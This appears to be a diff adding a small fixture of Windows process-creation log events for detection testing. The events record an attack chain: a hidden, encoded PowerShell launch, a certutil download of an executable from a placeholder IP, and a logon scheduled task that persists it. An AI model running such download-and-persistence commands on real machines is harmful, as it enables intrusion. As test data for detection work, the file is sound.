@@ -1,0 +1,5 @@
+{"TimeCreated": "2026-01-10T09:00:01Z", "EventID": 1, "Computer": "WS-014", "EventData": {"User": "CORP\\alice", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgA"}}
+{"TimeCreated": "2026-01-10T09:00:09Z", "EventID": 1, "Computer": "WS-014", "EventData": {"User": "CORP\\alice", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe /urlcache /f hxxp://198.51.100.7/a.exe C:\\Users\\Public\\a.exe"}}
+{"TimeCreated": "2026-01-10T09:01:30Z", "EventID": 1, "Computer": "WS-014", "EventData": {"User": "CORP\\alice", "Image": "C:\\Windows\\System32\\schtasks.exe", "CommandLine": "schtasks /create /tn Updater /tr C:\\Users\\Public\\a.exe /sc onlogon"}}
+{"TimeCreated": "2026-01-10T09:02:00Z", "EventID": 1, "Computer": "WS-014", "EventData": {"User": "CORP\\alice", "Image": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "notepad.exe"}}
+{"TimeCreated": "2026-01-10T09:02:30Z", "EventID": 3, "Computer": "WS-014", "EventData": {"Image": "x"}}
